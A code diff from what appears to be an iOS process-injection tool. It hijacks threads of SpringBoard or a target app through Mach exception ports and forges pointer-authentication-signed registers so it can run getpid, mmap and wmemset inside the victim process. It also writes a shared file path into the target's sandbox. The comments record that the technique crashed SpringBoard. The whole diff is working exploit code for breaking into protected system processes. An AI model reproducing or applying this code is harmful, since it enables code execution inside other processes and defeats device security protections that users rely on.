@@ -214,7 +214,7 @@ static int slow_reply(const rstate *st) {
 // Return address of slow calls. It must be a MISALIGNED pc: that raises a pc-alignment exception (EXC_BAD_ACCESS,
 // code EXC_ARM_DA_ALIGN) which goes to the exception port. An aligned unmapped address is an execute fault on an
 // unsigned page instead: code signing kills the process (this killed SpringBoard twice).
-static uint64_t g_fa_slow = 0x401ull;
+#define FA_SLOW 0x401ull
 // target mode: another armed thread raised its exception meanwhile - it continues with the state it has
 static int g_others;
 static void reply_unchanged(const exc_state_msg *m) {
@@ -230,10 +230,10 @@ static int exc_recv_mine(int timeout_ms) {
 int g_slow_to_ = 15000;
 static int slow_call(uint64_t fn, const uint64_t a[8], uint64_t *ret) {
     rstate st = g_cur.st; uint32_t fl = st.flags; memcpy(st.x, a, 64);
-    st.pc = inj_sign(1, fn & USTRIP, pcmod(fl, 0x7481)); st.lr = inj_sign(1, g_fa_slow, pcmod(fl, 0x77D3)); st.sp = inj_sign(3, g_csp, 0xCBED); st.flags = g_nopac ? fl : fl & 0xff000000u;
+    st.pc = inj_sign(1, fn & USTRIP, pcmod(fl, 0x7481)); st.lr = inj_sign(1, FA_SLOW, pcmod(fl, 0x77D3)); st.sp = inj_sign(3, g_csp, 0xCBED); st.flags = g_nopac ? fl : fl & 0xff000000u;
     if (!st.pc || !st.lr || !st.sp || slow_reply(&st)) return -1;
     extern int g_slow_to_; if (exc_recv_mine(g_slow_to_)) { L(@"[INJ] no exception after a call"); return -1; }
-    if (g_cur.exc != EXC_BAD_ACCESS || (g_cur.st.pc & USTRIP) != g_fa_slow) { L(@"[INJ] unexpected exception %d code %llx %llx pc %llx", g_cur.exc, g_cur.code[0], g_cur.code[1], g_cur.st.pc & USTRIP); return -1; }
+    if (g_cur.exc != EXC_BAD_ACCESS || (g_cur.st.pc & USTRIP) != FA_SLOW) { L(@"[INJ] unexpected exception %d code %llx %llx pc %llx", g_cur.exc, g_cur.code[0], g_cur.code[1], g_cur.st.pc & USTRIP); return -1; }
     g_slow++; if (ret) *ret = g_cur.st.x[0]; return 0;
 }
 static int slow_restore(void) {
@@ -552,7 +552,7 @@ static int slice_ok(void) {
     L(@"[INJ] this app runs as arm64e subtype %u, the system as %u", mine, sys); return !sys || sys == mine;
 }
 static int bootstrap_main(void) {
-    g_t0 = CFAbsoluteTimeGetCurrent(); g_writes = 0; g_kerr = 0; g_fa_slow = 0x401ull;
+    g_t0 = CFAbsoluteTimeGetCurrent(); g_writes = 0; g_kerr = 0;
 #if !__has_feature(ptrauth_calls)
     CHECK(0, "the app must be built for arm64e");
 #endif
@@ -748,7 +748,6 @@ static int bootstrap_main(void) {
         memset(a, 0, 64); if (slow_call(pump_sym("getpid"), a, &g_inj_sbpid)) break;
         STEP("getpid() inside SpringBoard: %llu", g_inj_sbpid);
         uint64_t m[8] = { 0, 0x4000, 3, 0x1002, ~0ull, 0 }; uint64_t A = 0; if (slow_call(pump_sym("mmap"), m, &A) || !A || A == ~0ull) break;
-        if (g_target) g_fa_slow = A + 0x1001ull;       // readable misaligned scratch address so ObjC TLS never retains 0x401
         if (g_target) {       // the shared file lies in the target's own container (its sandbox lets it open nothing else)
             char pth[192] = {0}; snprintf(pth, sizeof pth - 8, "%s/tmp/rl", g_tdir.fileSystemRepresentation); int bad = 0;
             if (g_live) { static const char *const at[] = { "%s/tmp", "%s/Library/Caches", "%s/Library", "%s/Documents", "/private/var/tmp", "/private/var/mobile/Library/Caches", "/private/var/mobile/Library/Caches/com.apple.keyboards", "/private/var/mobile/Library/Keyboard", "/private/var/mobile/Library/TextInput" };
@@ -888,7 +887,6 @@ int inject_target_phase2(void) {
         memset(a, 0, 64); if (slow_call(pump_sym("getpid"), a, &g_inj_sbpid)) break;
         STEP("getpid() inside the target: %llu", g_inj_sbpid);
         uint64_t m[8] = { 0, 0x4000, 3, 0x1002, ~0ull, 0 }; uint64_t A = 0; if (slow_call(pump_sym("mmap"), m, &A) || !A || A == ~0ull) break;
-        if (g_target) g_fa_slow = A + 0x1001ull;       // readable misaligned scratch address so ObjC TLS never retains 0x401
         char pth[192] = {0}; snprintf(pth, sizeof pth - 8, "%s/tmp/rl", g_tdir.fileSystemRepresentation); int bad = 0;
         for (size_t i = 0; i <= strlen(pth) && !bad; i += 4) { uint32_t v; memcpy(&v, pth + i, 4); uint64_t ww[8] = { A + i, v, 1 }; bad = slow_call(pump_sym("wmemset"), ww, &r); }
         if (bad || pump_local_create(&g_pumpA, pth, "main")) break;
